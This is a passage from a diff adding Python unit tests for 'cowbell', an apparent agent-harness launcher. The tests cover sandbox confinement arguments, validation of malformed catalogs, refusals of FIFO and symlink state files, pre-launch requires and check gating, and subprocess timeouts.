+            self.assertIn("door directory", hm._door_problem({"command": door}))
+            os.chmod(d, 0o755)
+            self.assertEqual(hm._door_problem({"command": door}), "")
+
+    def test_proxy_port_rides_beside_the_wall(self):
+        h = {"id": "stranger-walled", "kind": "pi", "unix_user": "stranger",
+             "nono_profile": "/etc/walls/stranger.json", "nono_proxy_port": 41234}
+        out = self._confine(CAT, self.house, h)
+        self.assertEqual(out, ["/usr/local/bin/agent-run", "stranger", "--", "/usr/bin/nono", "run", "--silent",
+                               "--profile", "/etc/walls/stranger.json", "--proxy-port", "41234", "--", "/bin/agent"])
+        self.assertNotIn("--proxy-port", self._confine(CAT, self.house, self._guest(nono_profile="/etc/w.json")))
+        for bad in ("41234", 80, True, 70000):
+            self.assertIn("port number", self._refused(CAT, self.house, {**h, "nono_proxy_port": bad}))
+        no_wall = {k: v for k, v in h.items() if k != "nono_profile"}
+        self.assertIn("needs a nono_profile", self._refused(CAT, self.house, no_wall))
+
+    def test_history_without_agent_run_refuses(self):
+        with self.assertRaises(SystemExit) as e:
+            self._history([], which={"sudo": "/usr/bin/sudo"})
+        self.assertIn("agent-run is not on PATH", str(e.exception))
+
+    # -- catalog and docs -------------------------------------------------------
+
+    def test_a_rendered_tier_row_loads_with_its_wall_and_folder(self):
+        cfg = Path(self.tmp) / "cfg"
+        cfg.mkdir()
+        exe = Path(self.tmp) / "pinned-gemini"
+        exe.write_text("#!/bin/sh\n")
+        (cfg / "harnesses.toml").write_text(
+            "schema = 1\n\n[[harness]]\n"
+            'id = "gemini-guest"\nkind = "gemini"\n'
+            f'command = "{exe}"\nunix_user = "guest"\n'
+            'nono_profile = "/etc/walls/house-guest.json"\n'
+            f'cwd = "{self.work}"\n'
+            '\n[[harness]]\nid = "lobby"\nkind = "pi"\ncommand = "/srv/lobby/bin/lobby"\n'
+            'unix_user = "stranger"\nwall = "door"\n')
+        with mock.patch.dict(os.environ, {"COWBELL_CONFIG_DIR": str(cfg)}):
+            cat = hm.load_catalog()
+        h = hm.harness_by_id(cat, "gemini-guest")
+        self.assertEqual((h["nono_profile"], h["cwd"], h["command"]),
+                         ("/etc/walls/house-guest.json", self.work, str(exe)))
+        self.assertTrue(hm.installed(h))  # listed by its pinned command, whatever `which gemini` says
+        self.assertEqual(hm.harness_by_id(cat, "lobby")["wall"], "door")
+
+    def test_seed_and_readme_document_the_door(self):
+        here = Path(__file__).resolve().parent.parent
+        for f in ("harnesses.toml", "README.md"):
+            text = (here / f).read_text()
+            self.assertIn('wall = "door"', text, f)
 
 
 class CatalogWriter(unittest.TestCase):
@@ -4137,6 +5032,292 @@ class CatalogCheck(unittest.TestCase):
         self.assertIn("place lab: allow_harness names unknown harness 'ghost'", out)
 
 
+class StrangerCatalogs(unittest.TestCase):
+    """`catalog --check` on the first files a stranger hands it: a named problem or a clean
+    ok, never a traceback. `catalog` reads the same loader, so its verdicts match."""
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        base = Path(self.tmp.name)
+        self.cfg, self.state = base / "cfg" / "cowbell", base / "state" / "cowbell"
+        self.cfg.mkdir(parents=True)
+        self.state.mkdir(parents=True)
+        self.seed_root = base / "seed"
+        self.seed_root.mkdir()
+        (self.seed_root / "harnesses.toml").write_text('schema = 1\n[[harness]]\nid = "claude"\n')
+        (self.state / "seed-fill.json").write_text(
+            json.dumps({"schema": 1, "ids": list(hm.SEED_FILL_IDS)}))
+        self.catalog = self.cfg / "harnesses.toml"
+        self.env = {
+            "COWBELL_CONFIG_DIR": str(self.cfg),
+            "COWBELL_STATE_DIR": str(self.state),
+            "HERDR_PLUGIN_ROOT": str(self.seed_root),
+            "HERDR_PLUGIN_CONFIG_DIR": str(base / "old-cfg"),
+            "HERDR_PLUGIN_STATE_DIR": str(base / "old-state"),
+            "COWBELL_MODE": "here",
+        }
+        self.saved = {k: os.environ.get(k) for k in self.env}
+        os.environ.update(self.env)
+        self._installed = mock.patch.object(hm, "installed", return_value=False)
+        self._installed.start()
+        self._trust = mock.patch.object(hm, "trust_available", return_value=False)
+        self._trust.start()
+        self._server_up = hm.server_up
+        hm.server_up = lambda: False
+
+    def tearDown(self):
+        hm.server_up = self._server_up
+        self._trust.stop()
+        self._installed.stop()
+        for k, v in self.saved.items():
+            if v is None:
+                os.environ.pop(k, None)
+            else:
+                os.environ[k] = v
+        self.tmp.cleanup()
+
+    def check(self, *argv):
+        out, err = io.StringIO(), io.StringIO()
+        with contextlib.redirect_stdout(out), contextlib.redirect_stderr(err):
+            rc = hm.main(list(argv))
+        return rc, out.getvalue() + err.getvalue()
+
+    def check3(self, *argv):
+        out, err = io.StringIO(), io.StringIO()
+        with contextlib.redirect_stdout(out), contextlib.redirect_stderr(err):
+            rc = hm.main(list(argv))
+        return rc, out.getvalue(), err.getvalue()
+
+    def refused(self, *argv):
+        out, err = io.StringIO(), io.StringIO()
+        with contextlib.redirect_stdout(out), contextlib.redirect_stderr(err):
+            with self.assertRaises(SystemExit) as cm:
+                hm.main(list(argv))
+        return str(cm.exception.code), out.getvalue() + err.getvalue()
+
+    def test_empty_comments_and_defaults_only_are_clean(self):
+        for text in ("harness = []\n", '[defaults]\nlane = "yellow"\n'):
+            with self.subTest(text=text):
+                self.catalog.write_text(text)
+                rc, out = self.check("catalog", "--check")
+                self.assertEqual(rc, 0, out)
+                self.assertIn("ok: 0 harnesses", out)
+
+    def test_an_empty_catalog_file_is_a_clean_refusal(self):
+        # a file that parses to no keys at all (truncated, comments-only) is not a
+        # catalog — cowbell never writes one — so every read refuses it by name.
+        for text in ("", "# just a note\n", "   \n"):
+            with self.subTest(text=text):
+                self.catalog.write_text(text)
+                msg, out = self.refused("catalog", "--check")
+                self.assertTrue(msg.startswith("cowbell: "), msg)
+                self.assertIn("empty catalog", msg)
+                self.assertNotIn("Traceback", out)
+                same, _ = self.refused("catalog")
+                self.assertEqual(msg, same)
+
+    def test_malformed_toml_is_one_clean_refusal(self):
+        self.catalog.write_text('[[harness]]\nid = \n')
+        msg, out = self.refused("catalog", "--check")
+        self.assertTrue(msg.startswith("cowbell: "), msg)
+        self.assertIn("harnesses.toml", msg)
+        self.assertNotIn("Traceback", out)
+        same, _ = self.refused("catalog")   # the same loader refuses plain `catalog`
+        self.assertEqual(msg, same)
+
+    def test_row_without_id_is_named_not_a_keyerror(self):
+        self.catalog.write_text('schema = 1\n[[harness]]\nkind = "claude"\ntitle = "No id"\n')
+        rc, out = self.check("catalog", "--check")
+        self.assertEqual(rc, 1, out)
+        self.assertIn("harness row with no id", out)
+        rc2, out2 = self.check("catalog")   # plain `catalog` shows the row, it does not crash
+        self.assertEqual(rc2, 0, out2)
+        self.assertIn("(missing id)", out2)
+
+    def test_duplicate_id_fails_by_name(self):
+        self.catalog.write_text('[[harness]]\nid = "a"\n[[harness]]\nid = "a"\n')
+        rc, out = self.check("catalog", "--check")
+        self.assertEqual(rc, 1, out)
+        self.assertIn("harness a: duplicate id", out)
+
+    def test_check_and_requires_must_be_argvs(self):
+        self.catalog.write_text(
+            '[[harness]]\nid = "a"\ncheck = "echo ok"\n'
+            '[[harness]]\nid = "b"\nrequires = "git"\n'
+            '[[harness]]\nid = "c"\nrequires = ["git", "status"]\n')
+        rc, out = self.check("catalog", "--check")
+        self.assertEqual(rc, 1, out)
+        self.assertIn("a: check must be one argv", out)
+        self.assertIn("b: requires must be a list of argvs", out)
+        self.assertIn("c: requires must be a list of argvs", out)
+
+    def test_wrong_shapes_are_named_not_tracebacks(self):
+        cases = [
+            ('[harness]\nid = "x"\n', "must be a list"),       # [harness] typo'd for [[harness]]
+            ('harness = "x"\n', "must be a list"),
+            ('harness = 5\n', "must be a list"),
+            ('harness = ["x"]\n', "must be a table"),        # a non-table row
+            ('defaults = "x"\n', "must be a table"),
+            ('places = "x"\n', "must be a table"),
+            ('[places.p]\nallow_harness = "x"\n', "must be a list"),
+            ('[places.p]\nallow_harness = [{x = 1}]\n', "must be a list of strings"),
+            ('[places.p]\ndefault_harness = ["a"]\n', "must be a string"),
+            ('schema = "x"\n', "schema must be an int"),
+            ('schema = true\n', "schema must be an int"),
+            ('[[harness]]\nid = 5\n', "must be a string"),
+            ('[[harness]]\ncommand = 5\n', "must be a string"),
+        ]
+        for text, want in cases:
+            with self.subTest(text=text):
+                self.catalog.write_text(text)
+                msg, out = self.refused("catalog", "--check")
+                self.assertTrue(msg.startswith("cowbell: "), (text, msg))
+                self.assertIn("harnesses.toml", msg)
+                self.assertIn(want, msg)
+                self.assertNotIn("Traceback", out)
+
+    def test_unknown_kind_is_just_uninstalled(self):
+        self.catalog.write_text('[[harness]]\nid = "x"\nkind = "definitely-not-a-real-cli-xyz"\n')
+        rc, out = self.check("catalog", "--check")
+        self.assertEqual(rc, 0, out)
+        self.assertIn("ok: 1 harnesses", out)
+        self.assertIn("skip x: not installed", out)
+
+    def test_unknown_top_level_keys_are_tolerated(self):
+        self.catalog.write_text('schema = 1\nbogus = 1\n[strange]\nx = 1\n[[harness]]\nid = "a"\n')
+        rc, out = self.check("catalog", "--check")
+        self.assertEqual(rc, 0, out)
+        self.assertIn("ok: 1 harnesses", out)
+
+    def test_unreadable_catalog_is_a_clean_refusal(self):
+        self.catalog.write_text('schema = 1\n')
+        real_open = os.open
+
+        def deny(path, *a, **k):
+            if str(path) == str(self.catalog):
+                raise PermissionError(13, "Permission denied")
+            return real_open(path, *a, **k)
+
+        with mock.patch.object(os, "open", side_effect=deny):
+            msg, out = self.refused("catalog", "--check")
+        self.assertEqual(msg, f"cowbell: {self.catalog}: Permission denied")
+        self.assertNotIn("Traceback", out)
+
+    def test_fifo_catalog_is_a_clean_refusal_not_a_hang(self):
+        os.mkfifo(self.catalog)
+        msg, out = self.refused("catalog", "--check")
+        self.assertTrue(msg.startswith("cowbell: "), msg)
+        self.assertIn("not a regular file", msg)
+        self.assertNotIn("Traceback", out)
+        same, _ = self.refused("catalog")   # plain `catalog` refuses the same way
+        self.assertEqual(msg, same)
+
+    def test_fifo_roster_is_a_clean_refusal_not_a_hang(self):
+        os.mkfifo(self.state / "roster.json")
+        with self.assertRaises(SystemExit) as cm:
+            hm.load_roster()
+        self.assertIn("not a regular file", str(cm.exception.code))
+        # and the tolerant schema sniff does not hang either
+        self.assertEqual(hm.roster_schema(self.state / "roster.json"), hm.SCHEMA)
+
+    def test_fifo_history_cache_is_a_clean_refusal_not_a_hang(self):
+        os.mkfifo(self.state / "history-cache.json")
+        hm.write_history_cache({"k": {"utterance": "x"}})         # returns, never blocks
+        self.assertFalse((self.state / "history-cache.json").is_file())
+        self.assertEqual(hm.history_cache(), {})                  # the reader refuses the same way
+
+    def test_history_cache_symlink_is_refused_not_followed(self):
+        # O_NOFOLLOW: a planted symlink at the cache path is refused, never written through (D4)
+        victim = Path(self.tmp.name) / "victim.txt"
+        victim.write_text("mine")
+        (self.state / "history-cache.json").symlink_to(victim)
+        hm.write_history_cache({"k": {"utterance": "x"}})
+        self.assertEqual(victim.read_text(), "mine")
+
+    def test_history_cache_round_trip_on_a_regular_file(self):
+        hm.write_history_cache({"k": {"utterance": "u", "session_id": "s"}})
+        self.assertEqual(hm.history_cache()["k"]["session_id"], "s")
+
+    def test_a_loose_old_history_cache_is_tightened(self):
+        cache = self.state / "history-cache.json"
+        cache.write_text("{}")
+        os.chmod(cache, 0o644)
+        hm.write_history_cache({"k": {"utterance": "u"}})
+        self.assertEqual(cache.stat().st_mode & 0o777, 0o600)
+
+    def test_truncated_roster_is_a_clean_refusal_not_a_traceback(self):
+        (self.state / "roster.json").write_text('{"schema": 1, "harnesses": [')
+        with self.assertRaises(SystemExit) as cm:
+            hm.load_roster()
+        self.assertIn("roster.json", str(cm.exception.code))
+
+    def test_bad_utf8_catalog_is_named_without_a_codec_dump(self):
+        self.catalog.write_bytes(b'schema = 1\nname = "\xff"\n')
+        msg, out = self.refused("catalog", "--check")
+        self.assertEqual(msg, f"cowbell: {self.catalog}: not valid UTF-8")
+        self.assertNotIn("Traceback", out)
+
+    def test_check_writable_names_a_non_int_schema_without_an_upgrade_nudge(self):
+        with self.assertRaises(hm.SchemaError) as cm:
+            hm.check_writable("two", "harnesses.toml")
+        self.assertEqual(str(cm.exception.code), "cowbell: harnesses.toml: schema must be an int")
+        with self.assertRaises(hm.SchemaError) as cm:            # a bool is not an int either
+            hm.check_writable(True, "harnesses.toml")
+        self.assertIn("schema must be an int", str(cm.exception.code))
+        with self.assertRaises(hm.SchemaError) as cm:            # a real int still gets the upgrade line
+            hm.check_writable(hm.SCHEMA + 1, "harnesses.toml")
+        self.assertIn("Upgrade cowbell", str(cm.exception.code))
+
+    def test_schema_far_newer_is_named_by_check(self):
+        self.catalog.write_text('schema = 99\n[[harness]]\nid = "a"\nkind = "zzz-none"\n')
+        rc, out, err = self.check3("catalog", "--check")
+        self.assertEqual(rc, 1, out)
+        self.assertIn("FAIL catalog is schema 99", out)
+        self.assertIn("checks up to schema 2", out)
+        self.assertEqual([l for l in err.splitlines() if l.startswith("cowbell:")],
+                         ["cowbell: check failed (1 problem)"])
+        rc2, _ = self.check("catalog")      # the newer file still reads for listing
+        self.assertEqual(rc2, 0)
+
+    def test_schema_one_rev_newer_reads_with_a_warn(self):
+        self.catalog.write_text('schema = 2\n[[harness]]\nid = "a"\nkind = "zzz-none"\n')
+        rc, out = self.check("catalog", "--check")
+        self.assertEqual(rc, 0, out)
+        self.assertIn("warn catalog is schema 2; this cowbell writes schema 1"
+                      " (newer file: read, never rewritten)", out)
+        self.assertIn("ok: 1 harnesses", out)
+
+    def test_schema_not_positive_is_named_by_check(self):
+        self.catalog.write_text('schema = 0\n')
+        rc, out, err = self.check3("catalog", "--check")
+        self.assertEqual(rc, 1, out)
+        self.assertIn("schema 0 must be a positive int", out)
+        self.assertIn("cowbell: check failed (1 problem)", err)
+
+    def test_check_failed_summary_counts_every_problem(self):
+        self.catalog.write_text('[[harness]]\nid = "a"\negress = "sideways"\n'
+                                '[[harness]]\nid = "a"\nkind = "zzz-none"\n')
+        rc, out, err = self.check3("catalog", "--check")
+        self.assertEqual(rc, 1, out)
+        self.assertIn("duplicate id", out)
+        self.assertIn("unknown egress", out)
+        self.assertIn("cowbell: check failed (2 problems)", err)
+
+    def test_place_allow_and_default_refuse_non_string_members(self):
+        # before this, [places.*] allow_harness = [{x=1}] / a list default_harness
+        # crashed TypeError in scoped_catalog/set(allow) on the picker path
+        for text, want in (
+            ('[places.p]\nallow_harness = [{x = 1}]\n', "allow_harness must be a list of strings"),
+            ('[places.p]\ndefault_harness = ["a"]\n', "default_harness must be a string"),
+        ):
+            with self.subTest(text=text):
+                self.catalog.write_text(text)
+                msg, out = self.refused("catalog", "--check")
+                self.assertTrue(msg.startswith("cowbell: "), msg)
+                self.assertIn(want, msg)
+                self.assertNotIn("Traceback", out)
+
+
 class FlagProbe(unittest.TestCase):
     """a harness's declared args are probed in its help, never launched."""
 
@@ -4172,6 +5353,10 @@ class FlagProbe(unittest.TestCase):
 
 class SubprocessTimeouts(unittest.TestCase):
     """A hung herdr or trust checker ends in a bounded wait, never an uncaught exception."""
+
+    def setUp(self):
+        _disarm_herdr_breaker()  # a prior test's timeout must not skip this one's calls
+        self.addCleanup(_disarm_herdr_breaker)  # and this one's trip must not skip a later test's
 
     def _hang(self, argv, **kw):
         self.kw = kw
@@ -4223,6 +5408,378 @@ class ZSuiteSeam(unittest.TestCase):
         self.assertEqual(os.environ.get("HERDR_SOCKET_PATH"), str(Path(_SENTINEL_DIR.name) / "no.sock"))
         if _SENTINEL_LOG.exists():
             self.fail("tests invoked the sentinel herdr: " + _SENTINEL_LOG.read_text())
+
+
+
+class RequiresCheck(unittest.TestCase):
+    """`requires` runs before launch; a stale `check` runs at launch after it; either failing refuses."""
+
+    def setUp(self):
+        os.environ["COWBELL_STATE_DIR"] = tempfile.mkdtemp()
+        self.row = {"id": "local-x", "kind": "sh", "check": ["sh", "-c", "echo PASS x"],
+                    "requires": [["true"]], "models": [], "family": "sh", "egress": "local", "trust_tool": "x"}
+
+    def tearDown(self):
+        os.environ.pop("COWBELL_STATE_DIR", None)
+
+    def test_no_check_is_always_accepted(self):
+        self.assertTrue(hm.accepted({"id": "plain"}))
+
+    def test_check_without_a_pass_is_not_accepted_but_still_startable(self):
+        self.assertFalse(hm.accepted(self.row))
+        self.assertEqual(hm.unavailable_reason({**self.row, "kind": "sh"}), "")
+
+    def test_pass_is_recorded_and_expires(self):
+        ok, last = hm.run_check(self.row)
+        self.assertTrue(ok)
+        self.assertEqual(last, "PASS x")
+        self.assertTrue(hm.accepted(self.row))
+        later = time.time() + hm.ACCEPT_MAX_AGE + 1
+        self.assertFalse(hm.accepted(self.row, now=later))
+
+    def test_detail_is_the_stdout_verdict_not_stderr_chatter(self):
+        row = {**self.row, "check": ["sh", "-c", "echo PASS y; echo loading >&2"]}
+        self.assertEqual(hm.run_check(row)[1], "PASS y")
+
+    def test_failed_check_does_not_accept(self):
+        row = {**self.row, "check": ["sh", "-c", "echo FAIL x; exit 1"]}
+        ok, last = hm.run_check(row)
+        self.assertFalse(ok)
+        self.assertEqual(last, "FAIL x")
+        self.assertFalse(hm.accepted(row))
+
+    def test_check_gets_a_timeout_and_expiry_fails_closed(self):
+        proc = mock.Mock(returncode=0, stdout="PASS x\n", stderr="")
+        with mock.patch("cowbell.run_bounded", return_value=proc) as run:
+            hm.run_check(self.row)
+        self.assertEqual(run.call_args.args[1], 5)
+        with mock.patch("cowbell.run_bounded", return_value=None):  # the bound was hit
+            ok, last = hm.run_check(self.row)
+        self.assertFalse(ok)
+        self.assertIn("timed out", last)
+        self.assertFalse(hm.accepted(self.row))
+        self.assertFalse(hm.load_accepts()["local-x"]["ok"])
+
+    def test_accept_file_is_owner_only(self):
+        hm.run_check(self.row)
+        self.assertEqual(hm.accept_path().stat().st_mode & 0o777, 0o600)
+
+    def test_requires_failure_refuses_launch(self):
+        row = {**self.row, "requires": [["true"], ["sh", "-c", "exit 75"]]}
+        with self.assertRaises(SystemExit) as cm:
+            hm.run_requires(row)
+        self.assertIn("exited 75", str(cm.exception))
+
+    def test_requires_success_passes(self):
+        hm.run_requires(self.row)  # does not raise
+
+    def test_registry_offers_unaccepted_row(self):
+        cat = {"harness": [self.row], "defaults": {}}
+        reg = hm.build_registry(cat, os.getcwd(), [], [], [], matcher=lambda _t: {"verdict": "unknown"})
+        self.assertEqual([r["harness"] for r in reg["startable"]], ["local-x"])
+
+    def test_a_catalog_row_shows_unproven_on_the_picker(self):
+        cat = {"harness": [self.row], "defaults": {}}
+        reg = hm.build_registry(cat, os.getcwd(), [], [], [], matcher=lambda _t: {"verdict": "ok"})
+        row = reg["startable"][0]
+        self.assertEqual(row["harness"], "local-x")
+        self.assertEqual(row["check"], self.row["check"])
+        self.assertNotIn("id", row)
+        choices = hm.picker_choices(reg)
+        shown = next(c for c in choices if c["target"].get("harness") == "local-x")
+        self.assertEqual(shown["section"], "start")
+        self.assertIn("unproven", hm.ANSI_RE.sub("", shown["line"]))
+
+    def _launch(self, row):
+        started = []
+        ctx = mock.Mock()
+        ctx.launch.start.side_effect = lambda *a, **k: started.append(a[1]["id"]) or {"pane_id": "p"}
+        with contextlib.redirect_stderr(io.StringIO()):
+            hm.launch({}, row, "n", os.getcwd(), ctx)
+        return started
+
+    def test_launch_runs_stale_check_then_starts(self):
+        self.assertEqual(self._launch(self.row), ["local-x"])
+        self.assertTrue(hm.accepted(self.row))
+
+    def test_launch_refuses_when_check_fails(self):
+        row = {**self.row, "check": ["sh", "-c", "echo FAIL z; exit 1"]}
+        with self.assertRaises(SystemExit) as cm:
+            self._launch(row)
+        self.assertIn("failed its check: FAIL z", str(cm.exception))
+
+    def test_launch_skips_fresh_check(self):
+        hm.run_check(self.row)
+        row = {**self.row, "check": ["sh", "-c", "exit 1"]}  # would fail if it ran
+        self.assertEqual(self._launch(row), ["local-x"])
+
+    def test_requires_run_before_check(self):
+        log = os.path.join(os.environ["COWBELL_STATE_DIR"], "order")
+        row = {**self.row, "requires": [["sh", "-c", f"echo requires >> {log}"]],
+               "check": ["sh", "-c", f"echo check >> {log}"]}
+        self._launch(row)
+        self.assertEqual(Path(log).read_text().split(), ["requires", "check"])
+
+    def test_catalog_check_rejects_malformed_fields(self):
+        bad = {**self.row, "check": "model-server accept x", "requires": ["model-server"]}
+        buf = io.StringIO()
+        with contextlib.redirect_stdout(buf), contextlib.redirect_stderr(buf):
+            rc = hm.cmd_catalog_check({"harness": [bad], "defaults": {}, "lanes": {}})
+        self.assertNotEqual(rc, 0)
+        self.assertIn("check must be one argv", buf.getvalue())
+        self.assertIn("requires must be a list of argvs", buf.getvalue())
+
+    def test_picker_marks_unproven_and_a_failing_check_refuses(self):
+        marked = {"harness": "local-x", "kind": "sh", "title": "local", "installed": True,
+                  "trust": {"verdict": "ok"}, "check": ["sh", "-c", "echo FAIL x; exit 1"]}
+        plain = {"harness": "plain", "kind": "sh", "title": "plain", "installed": True,
+                 "trust": {"verdict": "ok"}}
+        reg = {"root": ROOT, "subject": "internal", "live": [], "cold": [],
+               "startable": [marked, plain], "absent": []}
+        choices = hm.picker_choices(reg, [])
+
+        def visible(hid):
+            row = next(c for c in choices if c["target"].get("harness") == hid)
+            self.assertEqual(row["section"], "start")
+            return hm.ANSI_RE.sub("", row["line"])
+
+        self.assertIn("unproven", visible("local-x"))
+        self.assertNotIn("unproven", visible("plain"))
+        failing = {**self.row, "check": ["sh", "-c", "echo FAIL z; exit 1"]}
+        with self.assertRaises(SystemExit) as cm:
+            self._launch(failing)
+        self.assertIn("failed its check", str(cm.exception))
+
+    def test_unproven_stays_inside_a_narrow_picker(self):
+        def drawn(title, width):
+            row = {"harness": "agy", "kind": "agy", "title": title, "installed": True,
+                   "trust": {"verdict": "ok"}, "check": ["sh", "-c", "echo PASS x"]}
+            reg = {"root": ROOT, "subject": "internal", "live": [], "cold": [],
+                   "startable": [row], "absent": []}
+            choices = hm.picker_choices(reg, [], width=width)
+            text = hm.render_picker(reg, choices, width=width)
+            start = next(c for c in choices if c["section"] == "start")
+            line = text.splitlines()[start["row"]]
+            return line, hm.ANSI_RE.sub("", line)
+
+        line, plain = drawn("Antigravity (Gemini)", 56)
+        self.assertLessEqual(hm.visible_len(line), 56)
+        self.assertIn("unproven", plain)
+        _, plain = drawn("Antigravity (Gemini)", 100)
+        self.assertIn("Antigravity (Gemini)", plain)
+        self.assertIn("unproven", plain)
+        _, plain = drawn("local", 56)
+        self.assertIn("local", plain)
+        self.assertIn("unproven", plain)
+
+        def edge(width, verdict="ok"):
+            row = {"harness": "agy", "kind": "agy", "title": "Antigravity (Gemini)",
+                   "installed": True, "trust": {"verdict": verdict},
+                   "check": ["sh", "-c", "echo PASS x"]}
+            reg = {"root": ROOT, "subject": "internal", "live": [], "cold": [],
+                   "startable": [row], "absent": []}
+            choices = hm.picker_choices(reg, [], width=width)
+            if width is None:
+                text = hm.render_picker(reg, choices)
+            else:
+                text = hm.render_picker(reg, choices, width=width)
+            start = next(c for c in choices if c["section"] == "start")
+            line = text.splitlines()[start["row"]]
+            return line, hm.ANSI_RE.sub("", line)
+
+        _, plain = edge(None)
+        self.assertIn("Antigravity (Gemini)", plain)
+        self.assertIn("unproven", plain)
+        line, plain = edge(40)
+        self.assertIn("Antigravity (Gemini)", plain)
+        self.assertGreater(hm.visible_len(line), 40)
+        line, plain = edge(56, "overprivilege")
+        self.assertLessEqual(hm.visible_len(line), 56)
+        self.assertIn("unproven", plain)
+
+    def test_a_fresh_pass_clears_the_picker_mark(self):
+        hm.run_check(self.row)
+        startable = {"harness": "local-x", "kind": "sh", "title": "local", "installed": True,
+                     "trust": {"verdict": "ok"}, "check": self.row["check"]}
+        reg = {"root": ROOT, "subject": "internal", "live": [], "cold": [],
+               "startable": [startable], "absent": []}
+
+        def visible():
+            choices = hm.picker_choices(reg, [])
+            row = next(c for c in choices if c["target"].get("harness") == "local-x")
+            self.assertEqual(row["section"], "start")
+            return hm.ANSI_RE.sub("", row["line"])
+
+        self.assertNotIn("unproven", visible())
+        stored = hm.load_accepts()
+        stored["local-x"]["ts"] = time.time() - hm.ACCEPT_MAX_AGE - 1
+        hm.accept_path().write_text(json.dumps(stored) + "\n")
+        self.assertIn("unproven", visible())
+
+
+class BoundedSubprocess(unittest.TestCase):
+    """No subprocess cowbell runs for its own bookkeeping may hang the picker.
+    Every subprocess.run carries timeout=; the rest go through run_bounded, which
+    kills the child's whole group on a captured call and the child alone on an
+    attached one."""
+
+    SRC = Path(__file__).resolve().parent.parent / "cowbell.py"
+
+    def setUp(self):
+        os.environ["COWBELL_STATE_DIR"] = tempfile.mkdtemp()
+
+    def tearDown(self):
+        os.environ.pop("COWBELL_STATE_DIR", None)
+
+    def test_every_subprocess_run_carries_a_timeout(self):
+        bad = []
+        for node in ast.walk(ast.parse(self.SRC.read_text())):
+            if not (isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute)):
+                continue
+            f = node.func
+            if (f.attr == "run" and isinstance(f.value, ast.Name) and f.value.id == "subprocess"
+                    and not any(k.arg == "timeout" for k in node.keywords)):
+                bad.append(f"line {node.lineno}")
+        self.assertEqual(bad, [])
+
+    def test_only_the_named_handoffs_spawn_outside_run(self):
+        # exec_here (os.execv) replaces this process; spawn_here (subprocess.Popen)
+        # detaches a session leader. run_bounded is the only other Popen site —
+        # it is the bound. Any new unbounded spawn point fails here.
+        src = self.SRC.read_text()
+        self.assertEqual(src.count("subprocess.Popen("), 2)   # run_bounded, spawn_here
+        self.assertEqual(src.count("os.execv("), 1)           # exec_here
+
+    def test_a_hung_check_returns_inside_the_bound(self):
+        row = {"id": "hang", "kind": "sh", "check": ["sh", "-c", "sleep 600 & wait"]}
+        t0 = time.monotonic()
+        with mock.patch.object(hm, "CHECK_TIMEOUT", 0.5):
+            ok, last = hm.run_check(row)
+        self.assertLess(time.monotonic() - t0, 10)
+        self.assertFalse(ok)
+        self.assertIn("timed out", last)
+
+    def test_a_grandchild_holding_the_pipe_is_killed_with_the_group(self):
+        # The child exits at once; a grandchild keeps the captured pipe open and
+        # would write a marker at +2s. Only a group kill keeps it unborn.
+        marker = Path(tempfile.mkdtemp()) / "born"
+        row = {"id": "hang", "kind": "sh",
+               "check": ["sh", "-c", f"(sleep 2; touch {marker}) & exit 0"]}
+        t0 = time.monotonic()
+        with mock.patch.object(hm, "CHECK_TIMEOUT", 0.5):
+            hm.run_check(row)
+        self.assertLess(time.monotonic() - t0, 10)
+        time.sleep(3)
+        self.assertFalse(marker.exists())
+
+    def test_a_missing_check_binary_is_a_clean_failure(self):
+        row = {"id": "gone", "kind": "sh", "check": ["/nonexistent/cowbell-no-such-bin"]}
+        ok, last = hm.run_check(row)
+        self.assertFalse(ok)
+        self.assertIn("No such file", last)
+
+    def test_a_str_check_is_refused_as_the_validator_refuses_it(self):
+        for bad in ("true", "no such binary", ["true", 1], []):
+            ok, last = hm.run_check({"id": "strck", "kind": "sh", "check": bad})
+            self.assertFalse(ok, bad)
+            self.assertEqual(last, "check must be one argv, a list of strings", bad)
+
+    def test_a_missing_requires_binary_refuses_cleanly(self):
+        row = {"id": "gone", "requires": [["/nonexistent/cowbell-no-such-bin"]]}
+        with self.assertRaises(SystemExit) as e:
+            hm.run_requires(row)
+        self.assertIn("No such file", str(e.exception))
+
+    def test_a_str_requires_is_refused_as_the_validator_refuses_it(self):
+        want = "cowbell: refused — x: requires must be a list of argvs (lists of strings)"
+        for bad in ("true", ["true"], [["true"], "true"], [["true", 1]], [[]], 3):
+            with self.assertRaises(SystemExit) as e:
+                hm.run_requires({"id": "x", "requires": bad})
+            self.assertEqual(str(e.exception), want, bad)
+
+    def test_requires_is_checked_whole_before_any_entry_runs(self):
+        with tempfile.TemporaryDirectory() as d:
+            mark = os.path.join(d, "ran")
+            with self.assertRaises(SystemExit):
+                hm.run_requires({"id": "x", "requires": [["touch", mark], "true"]})
+            self.assertFalse(os.path.exists(mark))
+        hm.run_requires({"id": "x", "requires": [["true"]]})
+        hm.run_requires({"id": "x", "requires": []})
+        hm.run_requires({"id": "x"})
+
+    def test_a_nul_byte_in_argv_is_a_clean_failure(self):
+        proc = hm.run_bounded(["true\0x"], 5)
+        self.assertEqual(proc.returncode, 127)
+        self.assertTrue(proc.stderr)
+        ok, _ = hm.run_check({"id": "nul", "kind": "sh", "check": ["true\0x"]})
+        self.assertFalse(ok)
+        with self.assertRaises(SystemExit):
+            hm.run_requires({"id": "nul", "requires": [["true\0x"]]})
+
+    def test_a_captured_child_reads_eof_on_stdin(self):
+        # Hand this process a stdin with data waiting: an inherited fd 0 would
+        # let the child steal it; DEVNULL reads EOF at once.
+        r, w = os.pipe()
+        os.write(w, b"keystrokes\n")
+        saved = os.dup(0)
+        os.dup2(r, 0)
+        try:
+            proc = hm.run_bounded(["sh", "-c", "if read x; then echo data; else echo eof; fi"], 5)
+        finally:
+            os.dup2(saved, 0)
+            for fd in (saved, r, w):
+                os.close(fd)
+        self.assertEqual(proc.stdout.strip(), "eof")
+
+    def test_an_interrupt_during_a_captured_run_leaves_no_orphan_group(self):
+        # Ctrl-C does not reach a session leader, so run_bounded must kill the
+        # group itself. The interrupt is injected at communicate(), once the
+        # grandchild has written its pid; no real signal is sent to this process.
+        pidfile = Path(tempfile.mkdtemp()) / "gpid"
+        real = subprocess.Popen.communicate
+
+        def interrupted(self_, *a, **kw):
+            for _ in range(100):
+                if pidfile.exists() and pidfile.read_text().endswith("\n"):
+                    break
+                time.sleep(0.05)
+            raise KeyboardInterrupt
+
+        gpid = None
+        try:
+            with mock.patch.object(subprocess.Popen, "communicate", interrupted):
+                with self.assertRaises(KeyboardInterrupt):
+                    hm.run_bounded(["sh", "-c", f"sleep 600 & echo $! > {pidfile}; wait"], 30)
